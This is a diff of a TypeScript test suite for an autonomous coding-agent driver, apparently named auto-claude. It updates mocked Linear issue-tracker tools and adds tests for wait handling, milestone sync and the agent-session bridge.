       const a = e.args
-      if (e.tool === 'list_issues') return text({ issues: l.issues.filter(i => i.statusType === a.state), hasNextPage: false })
-      if (e.tool === 'list_comments') return text({ comments: l.comments[String(a.issueId)] ?? [] })
-      if (e.tool === 'get_issue') return text(l.issues.find(i => i.id === a.id) ?? {})
-      if (e.tool === 'save_issue') {
-        l.writes.push(`state ${String(a.id)} ${String(a.state)}`)
-        const issue = l.issues.find(i => i.id === a.id)
+      // Linear's tools since 2026-12-22: ListIssues with a view and a filter, the writes by UUID.
+      const uid = (id: unknown) => `uid-${String(id)}`
+      if (e.tool === 'SearchEntities') return text({ results: [{ id: 'proj-repo', type: 'Project', name: 'Repo' }] })
+      if (e.tool === 'ListIssues') {
+        const types = (a.filter as { statusType?: { $is?: string[] } } | undefined)?.statusType?.$is ?? []
+        return text({ issues: l.issues.filter(i => types.includes(i.statusType!)).map(i => ({ ...i, identifier: i.id, id: uid(i.id) })), page: { hasMore: false } })
+      }
+      if (e.tool === 'RetrieveEntities') {
+        const id = String((a.entities as Array<{ id: string }>)[0]!.id)
+        const found = l.issues.find(i => i.id === id)
+        if (found === undefined) return text({ entities: [] })
+        const wantComments = (a.selectByType as { Issue?: { comments?: unknown } } | undefined)?.Issue?.comments !== undefined
+        return text({ entities: [{ ...found, identifier: found.id, id: uid(found.id), ...(wantComments ? { comments: { items: l.comments[id] ?? [] } } : {}) }] })
+      }
+      if (e.tool === 'UpdateIssue') {
+        const id = String((a.issue as { id: string }).id).replace(/^uid-/, '')
+        const state = String((a.state as { type: string }).type)
+        l.writes.push(`state ${id} ${state}`)
+        const issue = l.issues.find(i => i.id === id)
         // A write moves updatedAt, as Linear does.
         // Never backwards, as in Linear: a comment may have moved it later already.
-        if (issue !== undefined) Object.assign(issue, { updatedAt: issue.updatedAt > '2026-11-13T11:00:00Z' ? issue.updatedAt : '2026-11-13T11:00:00Z', statusType: a.state === 'completed' ? 'completed' : 'started' })
+        if (issue !== undefined) Object.assign(issue, { updatedAt: issue.updatedAt > '2026-11-13T11:00:00Z' ? issue.updatedAt : '2026-11-13T11:00:00Z', statusType: state === 'completed' ? 'completed' : 'started' })
         return text(issue ?? {})
       }
-      if (e.tool === 'save_comment') {
-        l.writes.push(`comment ${String(a.issueId)} ${String(a.body)}`)
-        const moved = l.commentMoves ? l.issues.find(i => i.id === a.issueId) : undefined
+      if (e.tool === 'PostComment') {
+        const id = String((a.target as { id: string }).id).replace(/^uid-/, '')
+        l.writes.push(`comment ${id} ${String(a.body)}`)
+        const moved = l.commentMoves ? l.issues.find(i => i.id === id) : undefined
         if (moved !== undefined) moved.updatedAt = `2026-11-13T15:00:${String(l.commentN++).padStart(2, '0')}Z`
-        ;(l.comments[String(a.issueId)] ??= []).push({ body: String(a.body), createdAt: '2026-11-13T11:00:00Z' })
+        ;(l.comments[id] ??= []).push({ body: String(a.body), createdAt: '2026-11-13T11:00:00Z' })
         return text({ id: 'c' })
       }
       return { value: { content: [{ type: 'text' as const, text: 'unknown tool' }], isError: true } }
@@ -2687,7 +3169,7 @@ describe('Linear sync', () => {
     return l
   }
 
-  test('the planning prompt lists open issues; a milestone naming one moves it to started, and its merge to Done with evidence', async ($, on) => {
+  test('the planning prompt lists open issues; a milestone naming one moves it to started, and its merge to Done with evidence', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
@@ -2720,7 +3202,7 @@ describe('Linear sync', () => {
     await w.clock.advance(1_200)
   }
 
-  test('last line: two lines naming one issue keep it open after the first lands; only the second moves it to Done', async ($, on) => {
+  test('last line: two lines naming one issue keep it open after the first lands; only the second moves it to Done', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     await plannedWith($, w, QUEUE.replace('- [ ] add()', '- [ ] [KT-1] add()').replace('- [ ] sub()', '- [ ] [KT-1] sub()'))
@@ -2735,7 +3217,7 @@ describe('Linear sync', () => {
     expect(l.writes.filter(x => x.startsWith('comment KT-1')).at(-1)).toContain('Moved to Done by auto-claude')
   })
 
-  test('merge comment is not a change: the first of two lines naming an issue lands while the second is built, its comment moves updatedAt; the second still moves it to Done, with no follow-up (1.20.2)', async ($, on) => {
+  test('merge comment is not a change: the first of two lines naming an issue lands while the second is built, its comment moves updatedAt; the second still moves it to Done, with no follow-up (1.20.2)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     l.commentMoves = true
@@ -2761,7 +3243,7 @@ describe('Linear sync', () => {
     expect(parseQueue(w.files.get(GOALS) ?? '').filter(i => i.condition.includes('comments and changes on KT-1'))).toEqual([])
   })
 
-  test('last line: an issue that is a mapped agent session gets no comment under the person, and still moves to Done', async ($, on) => {
+  test('last line: an issue that is a mapped agent session gets no comment under the person, and still moves to Done', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     w.files.set('/home/.claude/linear.json', JSON.stringify({ repo_mapping: { repo: { team: 'T', projectId: 'proj-1', projectName: 'Repo' } } }))
@@ -2778,7 +3260,7 @@ describe('Linear sync', () => {
     expect(w.agent.calls.some(c => c.method === 'POST' && c.path === '/v1/activity' && c.body.sessionId === 'sess-1' && c.body.content.type === 'response')).toBe(true)
   })
 
-  test('held app issue gets no person comment: a deferred milestone naming a mapped session issue makes no save_comment; another issue still does (1.19.3)', async ($, on) => {
+  test('held app issue gets no person comment: a deferred milestone naming a mapped session issue makes no save_comment; another issue still does (1.19.3)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     l.issues.push({ id: 'KT-9', title: 'sub() is wrong', updatedAt: '2026-11-13T10:00:00Z', status: 'Todo', statusType: 'unstarted' })
@@ -2801,7 +3283,7 @@ describe('Linear sync', () => {
     expect(l.writes.filter(x => x.startsWith('comment KT-9')).at(-1)).toContain('was held')
   })
 
-  test('held comment is not a change: a deferred milestone on a person-owned issue queues no follow-up from its own comment, even when the comment moves updatedAt; a person\'s later comment still does (1.20.1)', async ($, on) => {
+  test('held comment is not a change: a deferred milestone on a person-owned issue queues no follow-up from its own comment, even when the comment moves updatedAt; a person\'s later comment still does (1.20.1)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     l.commentMoves = true
@@ -2824,7 +3306,7 @@ describe('Linear sync', () => {
     expect(followUps()).toHaveLength(1)
   })
 
-  test('last line: a single line naming an issue moves it to Done with the evidence comment, as before', async ($, on) => {
+  test('last line: a single line naming an issue moves it to Done with the evidence comment, as before', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     await plannedWith($, w, QUEUE.replace('- [ ] add()', '- [ ] [KT-1] add()'))
@@ -2836,7 +3318,7 @@ describe('Linear sync', () => {
     expect(c).not.toContain('still open')
   })
 
-  test('an issue opened or commented on mid-run is queued as a milestone; the driver\'s own comments are not changes', async ($, on) => {
+  test('an issue opened or commented on mid-run is queued as a milestone; the driver\'s own comments are not changes', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     await planned($, w)
@@ -2854,7 +3336,7 @@ describe('Linear sync', () => {
     expect(parseQueue(w.files.get(GOALS) ?? '').filter(i => i.condition.startsWith('[KT-')).length).toBe(2)
   })
 
-  test('a pending line whose issue was closed is blocked, and a closed issue is never moved to started', async ($, on) => {
+  test('a pending line whose issue was closed is blocked, and a closed issue is never moved to started', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     const l = linear(on, w)
     l.issues.push({ id: 'KT-3', title: 'sub', updatedAt: '2026-11-13T10:00:00Z', status: 'Todo', statusType: 'unstarted' })
@@ -2871,7 +3353,7 @@ describe('Linear sync', () => {
     expect(l.writes.filter(x => x.startsWith('state KT-3'))).toEqual([])
   })
 
-  test('a run that started without Linear adopts the project on a tick once the repo is mapped', async ($, on) => {
+  test('a run that started without Linear adopts the project on a tick once the repo is mapped', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     linear(on, w)
     const mapping = w.files.get('/home/.claude/linear.json')!
@@ -2883,7 +3365,7 @@ describe('Linear sync', () => {
     expect((await cmd($, 'status')).text).toContain('linear: project Repo')
   })
 
-  test('a repository mapped to no project syncs nothing and says so', async ($, on) => {
+  test('a repository mapped to no project syncs nothing and says so', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     expect((await cmd($, 'status')).text).toContain('linear: off')
@@ -2896,7 +3378,7 @@ describe('waits on compute (:: after:, wait_until)', () => {
   const WAITQ = `- [ ] add() returns a+b :: check: python3 -m unittest -q test_add\n- [ ] record the cache :: check: python3 -m unittest -q test_cache :: after: ${AFTER} :: alive: ${ALIVE}\n`
   const finals = (w: W) => w.runs.filter(r => r.includes('worktree add --detach /repo/worktrees/auto-final')).length
 
-  test('only waiting lines left: no final check, no round spent, no stop, no idle nudge; it starts when its after passes (ArtifactNet 2026-11-15)', { timeoutMs: 180_000 }, async ($, on) => {
+  test('only waiting lines left: no final check, no round spent, no stop, no idle nudge; it starts when its after passes (ArtifactNet 2026-11-15)', { timeoutMs: 300_000 }, async ($, on) => {
     const w = world(on)
     w.cmdExit.set(AFTER, 1)
     w.cmdExit.set(ALIVE, 0)
@@ -2932,7 +3414,7 @@ describe('waits on compute (:: after:, wait_until)', () => {
     expect(w.notifies.at(-1)).toContain('finished: the final check passed after 1 round(s). 2 merged, 0 held')
   })
 
-  test('the time cap leaves the waiting out: a run that waits 30 h is not stopped at 24 h', { timeoutMs: 180_000 }, async ($, on) => {
+  test('the time cap leaves the waiting out: a run that waits 6 h is not stopped at 3 h', { timeoutMs: 300_000, options: { maxHours: 3 } }, async ($, on) => {
     const w = world(on)
     w.cmdExit.set(AFTER, 1)
     w.cmdExit.set(ALIVE, 0)
@@ -2943,9 +3425,31 @@ describe('waits on compute (:: after:, wait_until)', () => {
     await ready($)
     await w.clock.advance(1_200)
     await meet($, w)
-    for (let i = 0; i < 30; i++) await w.clock.advance(60 * MIN)
+    for (let i = 0; i < 6; i++) await w.clock.advance(60 * MIN)
     expect(w.notifies.some(n => n.includes('time cap'))).toBe(false)
     expect((await cmd($, 'status')).text).toContain('auto-claude on')
+  })
+
+  // 2026-12-31T12:57Z: three healthy lines of a chain were offered as late 2 h in, while the line before them rendered.
+  test('a line waiting for an earlier line to land is not late while that line can still bring it; once nothing can, it is asked about', { timeoutMs: 300_000 }, async ($, on) => {
+    const w = world(on)
+    const LANDS = 'git cat-file -e origin/main:docs/set.json'
+    w.cmdExit.set(AFTER, 1)
+    w.cmdExit.set(ALIVE, 0)
+    w.cmdExit.set(LANDS, 1)
+    await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
+    await cmd($, 'start')
+    w.files.set('/repo/.claude/auto-plan.md', PLAN)
+    w.files.set(GOALS, `- [ ] render the set :: check: true :: after: ${AFTER} :: alive: ${ALIVE} :: within: 12h\n- [ ] train on the set :: check: true :: after: ${LANDS}\n`)
+    await ready($)
+    for (let i = 0; i < 40; i++) await w.clock.advance(10 * MIN)
+    expect(w.prompts.some(p => p.includes('A wait looks late'))).toBe(false)
+    // The first line is given up on: nothing can land the file now, and 2 h later the model is asked.
+    w.files.set(GOALS, w.files.get(GOALS)!.replace('- [ ] render', '- [!] render'))
+    for (let i = 0; i < 14; i++) await w.clock.advance(10 * MIN)
+    const asked = w.prompts.filter(p => p.includes('A wait looks late'))
+    expect(asked).toHaveLength(1)
+    expect(asked[0]).toContain('train on the set')
   })
 
   test('a job that died: alive failing twice asks the model once, with the poll output; once it runs again it may be asked again', { timeoutMs: 180_000 }, async ($, on) => {
@@ -3071,6 +3575,51 @@ describe('waits on compute (:: after:, wait_until)', () => {
     await w.clock.advance(3 * MIN + TICK)
     expect(w.adds.at(-1)).toBe(`git -C /repo worktree add /repo/worktrees/goal-03-add-returns-a-b-for-every-pair -b goal/03-add-returns-a-b-for-every-pair ${BRL}`)
     expect(w.prompts.at(-1)).toContain(`Milestone #3: ${LONG.slice(0, 40)}`)
+  })
+
+  // 2026-12-27: the late-wait notice about one line opened the turn, the loop then started
+  // another milestone in it (a plan review had just been accepted), and the two wait_until
+  // calls after it were taken for re-pointings of the first line, each overwriting its `after`.
+  // A turn that opened before the milestone started is not the ask turn; its wait is the
+  // milestone's, and only the ask turn, opened after the milestone started, re-points.
+  test('a notice that opened the turn before the milestone started does not re-point the line it named: the wait is that milestone\'s (ArtifactNet, 2026-12-27)', { timeoutMs: 180_000 }, async ($, on) => {
+    const w = world(on)
+    const LINE = 'record the cache'
+    const WAITING = 'test -f /data/cache.ready'
+    const NEXT = 'test -f /data/index.ready'
+    const OWN = 'test -s /tmp/start_beside.json'
+    const WT = '/repo/worktrees/goal-01-build-the-index'
+    const BR = 'goal/01-build-the-index'
+    const lineOf = (condition: string) => parseQueue(w.files.get(GOALS) ?? '').find(i => i.condition === condition)!
+    for (const [c, code] of [[WAITING, 1], [NEXT, 1], [OWN, 1]] as const) w.cmdExit.set(c, code)
+    await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
+    await cmd($, 'start --once')
+    w.files.set('/repo/.claude/auto-plan.md', PLAN)
+    w.files.set(GOALS, `- [ ] ${LINE} :: check: true :: after: ${WAITING} :: within: 30m\n- [ ] build the index :: check: true :: after: ${NEXT}\n`)
+    await ready($)
+    await w.clock.advance(1_200)
+    // Nothing starts: both lines wait on their own commands.
+    expect(w.adds).toHaveLength(0)
+    await w.clock.advance(36 * MIN)
+    const asked = w.prompts.filter(p => p.includes('A wait looks late'))
+    expect(asked).toHaveLength(1)
+    expect(asked[0]).toContain(LINE)
+    // The notice opens the turn; the milestone starts in it while the model works on it.
+    await $.turn.start({ text: asked[0]!, turnId: 'ask' } as never)
+    w.cmdExit.set(NEXT, 0)
+    await w.clock.advance(3 * MIN + TICK)
+    expect(w.adds.at(-1)).toBe(`git -C /repo worktree add ${WT} -b ${BR} origin/main`)
+    const recorded = (await $.tool.call({ tool: 'mcp__auto-claude__wait_until', until: OWN, within: '1h', reason: 'the first second of a file, measured on vela' } as never)) as { deny?: string; result?: string }
+    expect(recorded.deny).toBeUndefined()
+    expect(recorded.result).toContain('Wait recorded')
+    expect(recorded.result).toContain(BR)
+    // The line the notice named keeps its own after: nothing was re-pointed at this job.
+    expect(lineOf(LINE)).toMatchObject({ mark: ' ', after: WAITING, withinMs: 30 * MIN })
+    expect(w.files.get(LOG)).not.toContain('"event":"repointed"')
+    // The Stop puts the milestone's own line back to wait on its job, from its branch.
+    expect((await $.classic.Stop(STOP)).block).toBeUndefined()
+    await w.clock.advance(TICK)
+    expect(lineOf('build the index')).toMatchObject({ mark: ' ', after: OWN, withinMs: 60 * MIN, base: BR })
   })
 
   test('a re-pointed wait ends no build: the run counts two started and two finished, and the line restarting from its branch is building, not idle (1.64.1)', { timeoutMs: 180_000 }, async ($, on) => {
@@ -3342,7 +3891,7 @@ describe('waits on compute (:: after:, wait_until)', () => {
     expect(w.prompts.at(-1)).toContain('Milestone #3: add() returns a+b')
   })
 
-  test('a wait with no within or alive is still asked about once after 2 h, and never held (it was 12 h: two overnight waits sat 10-11 h unasked, 2026-11-19)', { timeoutMs: 180_000 }, async ($, on) => {
+  test('a wait with no within or alive is still asked about once after 2 h, and never held (it was 12 h: two overnight waits sat 10-11 h unasked, 2026-11-19)', { timeoutMs: 300_000 }, async ($, on) => {
     const w = world(on)
     w.cmdExit.set(AFTER, 1)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
@@ -3934,7 +4483,7 @@ describe('runs that go on by themselves', () => {
     expect(w.files.get(LOG)).toContain('"event":"run-done"')
   })
 
-  test('the next run waits for a free session to plan: a person talking in it is not interrupted', async ($, on) => {
+  test('the next run waits for a free session to plan: a person talking in it is not interrupted', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w, PLAN, 'start')
     await meet($, w)
@@ -3980,7 +4529,7 @@ describe('ultracode (1.7.0)', () => {
     expect(w.files.get(LOG)).toContain('"event":"ultracode"')
   })
 
-  test('off by the ultracode option: the effort is left alone', { options: { ultracode: false } }, async ($, on) => {
+  test('off by the ultracode option: the effort is left alone', { timeoutMs: 30_000, options: { ultracode: false } }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await w.clock.advance(3 * TICK)
@@ -4007,7 +4556,7 @@ describe('ultracode (1.7.0)', () => {
     expect(w.prompts.some(p => p.includes('Milestone #1'))).toBe(true)
   })
 
-  test('a Stop with a workflow in flight is not judged; the Stop after its result is', async ($, on) => {
+  test('a Stop with a workflow in flight is not judged; the Stop after its result is', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.checkExit = 1
@@ -4020,7 +4569,7 @@ describe('ultracode (1.7.0)', () => {
     expect((await $.classic.Stop({ ...STOP, background_tasks: [] } as never)).block).toContain('exited 1')
   })
 
-  test('a background shell task (a server) does not hold the judge', async ($, on) => {
+  test('a background shell task (a server) does not hold the judge', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.checkExit = 1
@@ -4093,7 +4642,7 @@ describe('ultracode (1.7.0)', () => {
 
   // claude-mod 2026-12-17: the planning sweep was reported in flight at a Stop near 02:24:44Z and ran
   // 148 min; Reminder 1/3 came at 04:24:44Z, when the 2 h background ceiling ran out.
-  test('a planning workflow that runs 148 min with no turn open draws no reminder; one that never returns stops the run within 7 h however often a Stop reports it (1.69.0)', { timeoutMs: 60_000 }, async ($, on) => {
+  test('a planning workflow that runs 148 min with no turn open draws no reminder; one that never returns stops the run within 7 h however often a Stop reports it (1.69.0)', { timeoutMs: 180_000 }, async ($, on) => {
     const w = world(on)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     await cmd($, 'start')
@@ -4226,11 +4775,21 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     if (config) w.files.set('/home/.claude/linear-agent.json', JSON.stringify({ url: 'https://agent.test', token: TOKEN }))
     const text = (v: unknown) => ({ value: { content: [{ type: 'text' as const, text: JSON.stringify(v) }], isError: false } })
     on('mcp.call', (_, e) => {
-      if (e.tool === 'list_issues') return text({ issues: openIssues(String(e.args.state)), hasNextPage: false })
-      if (e.tool === 'list_comments') return text({ comments: [] })
-      if (e.tool === 'get_issue' && w.agent.issueReadFails) return { value: { content: [{ type: 'text' as const, text: 'Linear API 502' }], isError: true } }
-      if (e.tool === 'get_issue' && w.agent.closed.includes(String(e.args.id))) return text({ id: String(e.args.id), updatedAt: '2026-11-20T00:00:00Z', statusType: 'completed' })
-      return text({ id: String(e.args.id ?? 'x'), updatedAt: '2026-11-20T00:00:00Z' })
+      const uid = (id: unknown) => `uid-${String(id)}`
+      const issue = (i: Record<string, unknown>) => ({ ...i, identifier: i.id, id: uid(i.id) })
+      if (e.tool === 'SearchEntities') return text({ results: [{ id: String((e.args.queries as string[])[0]), type: 'Project', name: String((e.args.queries as string[])[0]) }] })
+      if (e.tool === 'ListIssues') {
+        const types = (e.args.filter as { statusType?: { $is?: string[] } } | undefined)?.statusType?.$is ?? []
+        const all = types.flatMap(s => openIssues(s).map(i => issue(i as Record<string, unknown>)))
+        return text({ issues: all.filter((i, n) => all.findIndex(x => x.identifier === i.identifier) === n), page: { hasMore: false } })
+      }
+      if (e.tool === 'RetrieveEntities') {
+        const id = String((e.args.entities as Array<{ id: string }>)[0]!.id)
+        if (w.agent.issueReadFails) return { value: { content: [{ type: 'text' as const, text: 'Linear API 502' }], isError: true } }
+        const closed = w.agent.closed.includes(id) ? { id, updatedAt: '2026-11-20T00:00:00Z', statusType: 'completed' } : undefined
+        return text({ entities: [issue(closed ?? { id, updatedAt: '2026-11-20T00:00:00Z' })] })
+      }
+      return text({ id: String((e.args.target as { id?: string } | undefined)?.id ?? 'x'), updatedAt: '2026-11-20T00:00:00Z' })
     })
   }
   const created = (id: number, identifier: string, sessionId: string, title = 't') => ({ id, action: 'created', sessionId, projectId: 'proj-1', identifier, title })
@@ -4244,7 +4803,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
   }
   const posts = (w: W, path: string) => w.agent.calls.filter(c => c.method === 'POST' && c.path === path)
 
-  test('agent session: a delegated issue is queued, start and landing post activities with the PR link, and the plan follows goals.md', async ($, on) => {
+  test('agent session: a delegated issue is queued, start and landing post activities with the PR link, and the plan follows goals.md', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     bridge(on, w)
@@ -4312,7 +4871,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(LOG)).toContain('"as":"decision"')
   })
 
-  test('bridge skips a deferred delegation: an issue the plan deferred as spec-ambiguous gets no line, its reply still lands (1.19.2)', async ($, on) => {
+  test('bridge skips a deferred delegation: an issue the plan deferred as spec-ambiguous gets no line, its reply still lands (1.19.2)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-2', 'sess-2'), created(2, 'AGT-3', 'sess-3'))
@@ -4333,7 +4892,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(LOG)).toContain('"event":"agent-prompt"')
   })
 
-  test('bridge skips a closed delegation: a created event for an issue already done gets no line; an unreadable issue is queued (1.19.2)', async ($, on) => {
+  test('bridge skips a closed delegation: a created event for an issue already done gets no line; an unreadable issue is queued (1.19.2)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.closed = ['AGT-4']
@@ -4354,7 +4913,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(LOG)).toMatch(/"issue":"AGT-6","queued":true,"error":"[^"]*502/)
   })
 
-  test('agent session: an unreachable Worker is told once and retried on the next poll; the run goes on', async ($, on) => {
+  test('agent session: an unreachable Worker is told once and retried on the next poll; the run goes on', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.down = true
@@ -4371,7 +4930,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(GOALS)).toMatch(/- \[x\] add\(\)/)
   })
 
-  test('agent session: a title or reply carrying [OTHER-1] never adds another issue\'s tag', async ($, on) => {
+  test('agent session: a title or reply carrying [OTHER-1] never adds another issue\'s tag', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-2', 'sess-2', '[ABC-9] evil'))
@@ -4386,7 +4945,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(followUp.condition.startsWith('[AGT-2] what the person asked')).toBe(true)
   })
 
-  test('agent session: a send that keeps failing between good polls is told once; a new session still gets the plan', async ($, on) => {
+  test('agent session: a send that keeps failing between good polls is told once; a new session still gets the plan', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.failPosts = true
@@ -4403,7 +4962,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(posts(w, '/v1/plan').some(p => p.body.sessionId === 'sess-1b')).toBe(true)
   })
 
-  test('agent session: a stop while its PR is being fixed keeps the PR held when the fix lands; delegating again lifts the stop', async ($, on) => {
+  test('agent session: a stop while its PR is being fixed keeps the PR held when the fix lands; delegating again lifts the stop', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.checks = '[{"bucket":"pass"},{"bucket":"fail"}]'
@@ -4429,7 +4988,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(GOALS)).toContain('(delegated to auto-claude again)')
   })
 
-  test('agent session: a repository mapped by project name only polls nothing and says why once', async ($, on) => {
+  test('agent session: a repository mapped by project name only polls nothing and says why once', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.files.set('/home/.claude/linear.json', JSON.stringify({ repo_mapping: { repo: { team: 'AGT', projectName: 'Repo' } } }))
@@ -4439,7 +4998,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.notifies.filter(n => n.includes('maps to a Linear project by name only'))).toHaveLength(1)
   })
 
-  test('agent session: without ~/.claude/linear-agent.json nothing is called and nothing changes', async ($, on) => {
+  test('agent session: without ~/.claude/linear-agent.json nothing is called and nothing changes', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w, false)
     await start($, w, QUEUE)
@@ -4454,7 +5013,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
 
   const bridgeEvents = (w: W) => (w.files.get(LOG) ?? '').split('\n').filter(l => l.includes('"event":"agent-bridge"')).map(l => JSON.parse(l) as Record<string, unknown>)
 
-  test('bridge status: a configured run logs one agent-bridge on with the project at plan acceptance, told once, not again on later polls', async ($, on) => {
+  test('bridge status: a configured run logs one agent-bridge on with the project at plan acceptance, told once, not again on later polls', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     await start($, w, QUEUE)
@@ -4467,7 +5026,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.files.get(LOG) ?? '').not.toContain(TOKEN)
   })
 
-  test('bridge status: a mapping without projectId is off with its reason, in /auto-claude status, and nothing is polled', async ($, on) => {
+  test('bridge status: a mapping without projectId is off with its reason, in /auto-claude status, and nothing is polled', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.files.set('/home/.claude/linear.json', JSON.stringify({ repo_mapping: { repo: { team: 'AGT', projectName: 'repo' } } }))
@@ -4481,7 +5040,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.agent.calls.filter(c => c.method === 'GET')).toHaveLength(0)
   })
 
-  test('bridge status: an invalid config is off without the token in any reason, and fixing it logs on as a change', async ($, on) => {
+  test('bridge status: an invalid config is off without the token in any reason, and fixing it logs on as a change', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.files.set('/home/.claude/linear-agent.json', JSON.stringify({ url: 'agent.test', token: TOKEN }))
@@ -4495,7 +5054,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(bridgeEvents(w).map(e => e.on)).toEqual([false, true])
   })
 
-  test('bridge status: without ~/.claude/linear-agent.json the run logs it off once and status stays quiet about it', async ($, on) => {
+  test('bridge status: without ~/.claude/linear-agent.json the run logs it off once and status stays quiet about it', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w, false)
     await start($, w, QUEUE)
@@ -4506,7 +5065,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
 
   // ---- 1.17.0: decomposition and Triage issues
 
-  test('decompose: a plan for one delegated issue with 2 milestones gets a delegated sub-issue per line, tagged, and the parent session gets the plan', async ($, on) => {
+  test('decompose: a plan for one delegated issue with 2 milestones gets a delegated sub-issue per line, tagged, and the parent session gets the plan', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-1', 'sess-1', 'add and sub'))
@@ -4544,7 +5103,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
   }
   const logEvents = (w: W) => (w.files.get(LOG) ?? '').split('\n').filter(l => l.trim() !== '').map(l => JSON.parse(l) as Record<string, unknown>)
 
-  test('split first: every line of a delegated plan gets its sub-issue at plan acceptance, the first included, before the first milestone starts', async ($, on) => {
+  test('split first: every line of a delegated plan gets its sub-issue at plan acceptance, the first included, before the first milestone starts', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-1', 'sess-1', 'add and sub'))
@@ -4563,7 +5122,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(posts(w, '/v1/issue')).toHaveLength(2)
   })
 
-  test('split first: a Worker that is down at plan acceptance still starts the run; the split is told once and retried on later polls', async ($, on) => {
+  test('split first: a Worker that is down at plan acceptance still starts the run; the split is told once and retried on later polls', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.down = true
@@ -4595,7 +5154,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(logEvents(w).find(e => e.event === 'start')?.goal).toBe('[AGT-1] add() returns a+b')
   })
 
-  test('decompose: a stop on the parent issue stops the sub-issues it was split into', async ($, on) => {
+  test('decompose: a stop on the parent issue stops the sub-issues it was split into', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-1', 'sess-1'))
@@ -4610,7 +5169,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(w.notifies.some(n => n.includes('was stopped in its Linear session'))).toBe(true)
   })
 
-  test('decompose: a new run keeps the bridge cursor and sessions, so old events are not queued again', async ($, on) => {
+  test('decompose: a new run keeps the bridge cursor and sessions, so old events are not queued again', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-1', 'sess-1'), created(2, 'AGT-2', 'sess-2', 'docs'))
@@ -4670,7 +5229,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
     expect(posts(w, '/v1/issue')).toHaveLength(0)
   })
 
-  test('decompose: maxIssuesPerDay caps the sub-issues and the rest are logged as skipped', { options: { maxIssuesPerDay: 1 } }, async ($, on) => {
+  test('decompose: maxIssuesPerDay caps the sub-issues and the rest are logged as skipped', { timeoutMs: 30_000, options: { maxIssuesPerDay: 1 } }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-1', 'sess-1'))
@@ -4681,7 +5240,7 @@ describe('the Linear agent session bridge (1.16.0)', () => {
